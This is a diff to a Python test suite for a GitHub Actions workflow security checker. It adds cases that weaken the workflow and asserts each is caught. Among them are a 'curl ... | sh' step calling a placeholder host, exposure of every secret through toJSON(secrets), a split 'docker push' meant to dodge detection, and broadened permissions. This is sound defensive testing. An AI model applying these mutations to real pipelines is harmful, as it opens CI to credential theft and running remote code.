@@ -47,10 +47,9 @@ ORIGINAL = WF.read_text() if WF.exists() else ""
      "    timeout-minutes: 150\n    permissions:\n      contents: read\n      id-token: write\n", "id-token: write"),
     ("    timeout-minutes: 150\n    permissions:\n      contents: read\n",
      "    timeout-minutes: 150\n    permissions:\n      contents: write\n", "contents: write"),
-    ("  scan:\n    needs: [plan, build]\n    if: needs.build.result == 'success'\n    runs-on: ubuntu-24.04\n"
-     "    timeout-minutes: 30\n    permissions: {}\n",
-     "  scan:\n    needs: [plan, build]\n    if: needs.build.result == 'success'\n    runs-on: ubuntu-24.04\n"
-     "    timeout-minutes: 30\n    permissions:\n      contents: read\n", "no rights and no secrets"),
+    ("    timeout-minutes: 30\n    permissions: {}\n    steps:\n      - uses: actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093  # v4.3.0\n        with:\n          name: images-",
+     "    timeout-minutes: 30\n    permissions:\n      contents: read\n    steps:\n      - uses: actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093  # v4.3.0\n        with:\n          name: images-",
+     "no rights and no secrets"),
     ("uses: actions/attest-build-provenance@4d101475d8b20a2381f78447822ac1eab6504dd8",
      "uses: actions/attest-build-provenance@v4", "not pinned to a full commit SHA"),
     ("uses: actions/download-artifact@d3f86a106a0bac45b974a628896c90dbdf5c8093",
@@ -59,9 +58,29 @@ ORIGINAL = WF.read_text() if WF.exists() else ""
      "        run: deploy/scripts/build-images.sh pin-bases --check ${{ inputs.stage }}\n      - name: Recording build",
      "expression inside a shell script"),
     ("    environment: image-registry\n", "", "image-registry environment"),
-    ("github.event_name == 'workflow_dispatch' && inputs.publish && ", "", "only by hand"),
-    ("            docker.io|docker.io/*|index.docker.io*|registry-1.docker.io*|registry.hub.docker.com*)",
+    ("always() && !cancelled() && github.event_name == 'workflow_dispatch' && inputs.publish &&",
+     "always() && !cancelled() && inputs.publish &&", "only by hand"),
+    # review WB-04: reformulations that the first checker missed
+    ("always() && !cancelled() && github.event_name == 'workflow_dispatch' && inputs.publish &&",
+     "always() && !cancelled() && github.event_name != 'workflow_dispatch' || inputs.publish &&",
+     "condition must be exactly"),
+    ("      WEBCHECK_NO_TRIVY: \"1\"", "      WEBCHECK_NO_TRIVY: \"0\"", "WEBCHECK_NO_TRIVY must be 1"),
+    ("    needs: [plan, build, attest]\n    if: needs.build.result == 'success' && needs.attest.result == 'success'",
+     "    needs: [plan, build]\n    if: needs.build.result == 'success'", "must wait for the attestations"),
+    ("docker run --rm --read-only --cap-drop ALL --security-opt no-new-privileges --pids-limit 512",
+     "docker run --rm --pids-limit 512", "isolated container"),
+    ("      - name: Build record\n        run: |\n",
+     "      - name: Build record\n        run: |\n          trivy image webcheck-web:x\n", "trivy may run only"),
+    ("      - name: Build record\n        run: |\n",
+     "      - name: Build record\n        run: |\n          docker image p\\\n            ush webcheck-web:x\n",
+     "only the publish job may push"),
+    ("          name: images-${{ github.run_id }}\n          path: artifact\n      - name: Fetch trivy",
+     "          name: images-${{ github.run_id }}\n          path: artifact\n          run-id: 1\n"
+     "          github-token: ${{ github.token }}\n      - name: Fetch trivy", "may take only name and path"),
+    ("            docker.io|docker.io[/:]*|index.docker.io*|registry-1.docker.io*|registry.hub.docker.com*|hub.docker.com*)",
      "            docker.io)", "accepted"),
+    ("            *.*|*:*|localhost) ;;", "            *) ;;", "accepted"),
+    ('          [ "$IMAGE_REGISTRY" = "${IMAGE_REGISTRY_APPROVED:-}" ] || {', '          true || {', "accepted"),
     ("          case \"$stage\" in resolve|record|build) ;;", "          case \"$stage\" in *) ;;", "wanted None"),
     ("      - name: Verify (users, labels, pins, no pip, manifest, both negative checks, nginx -t)\n        run: |\n"
      "          set -o pipefail\n          deploy/scripts/build-images.sh verify 2>&1 | tee \"$RUNNER_TEMP/out/verify.log\"\n",
@@ -93,3 +112,40 @@ def test_the_attest_job_runs_no_other_shell(tmp_path):
     doc["jobs"]["attest"]["steps"].append({"name": "extra", "run": "curl https://example.invalid/x | sh"})
     rc, problems = _run(tmp_path, yaml.safe_dump(doc, sort_keys=False).replace("true:", "on:"))
     assert rc == 1 and any("only shell step must be the hash check" in p for p in problems), problems
+
+
+@pytest.mark.parametrize("job_yaml,expect", [
+    ("    env:\n      ALL: ${{ toJSON(secrets) }}\n", "secrets used other than"),
+    ("    env:\n      P: ${{ secrets['REGISTRY_PASSWORD'] }}\n", "secrets used other than"),
+    ("    container: aquasec/trivy:latest\n", "job-level 'container'"),
+    ("    services:\n      db:\n        image: x\n", "job-level 'services'"),
+])
+def test_job_level_reformulations_are_caught(tmp_path, job_yaml, expect):
+    anchor = "    timeout-minutes: 30\n    permissions: {}\n    steps:\n"      # the scan job
+    assert ORIGINAL.count(anchor) == 1
+    rc, problems = _run(tmp_path, ORIGINAL.replace(anchor, anchor.replace("    steps:\n", job_yaml + "    steps:\n")))
+    assert rc == 1 and any(expect in p for p in problems), problems
+
+
+def test_write_all_permissions_are_reported_not_a_crash(tmp_path):
+    anchor = "    timeout-minutes: 30\n    permissions: {}\n"
+    rc, problems = _run(tmp_path, ORIGINAL.replace(anchor, "    timeout-minutes: 30\n    permissions: write-all\n"))
+    assert rc == 1 and any("write-all" in p for p in problems), problems
+
+
+@pytest.mark.parametrize("other,expect", [
+    ("name: x\non: [push, pull_request_target]\npermissions: {}\njobs:\n  a:\n    runs-on: ubuntu-24.04\n"
+     "    steps:\n      - run: echo\n", "pull_request_target"),
+    ("name: x\non: push\npermissions: {}\njobs:\n  a:\n    uses: acme/y/.github/workflows/z.yml@main\n"
+     "    secrets: inherit\n", "reusable workflow not pinned"),
+    ("name: x\non: push\npermissions: {}\njobs:\n  a:\n    uses: acme/y/.github/workflows/z.yml@main\n"
+     "    secrets: inherit\n", "secrets: inherit"),
+    ("name: x\non: push\npermissions: write-all\njobs:\n  a:\n    runs-on: ubuntu-24.04\n    steps:\n"
+     "      - run: echo\n", "top-level permissions 'write-all'"),
+])
+def test_every_workflow_is_checked(tmp_path, other, expect):
+    wf = tmp_path / ".github" / "workflows"
+    wf.mkdir(parents=True)
+    (wf / "other.yml").write_text(other)
+    rc, problems = _run(tmp_path, ORIGINAL)
+    assert rc == 1 and any(expect in p for p in problems), problems
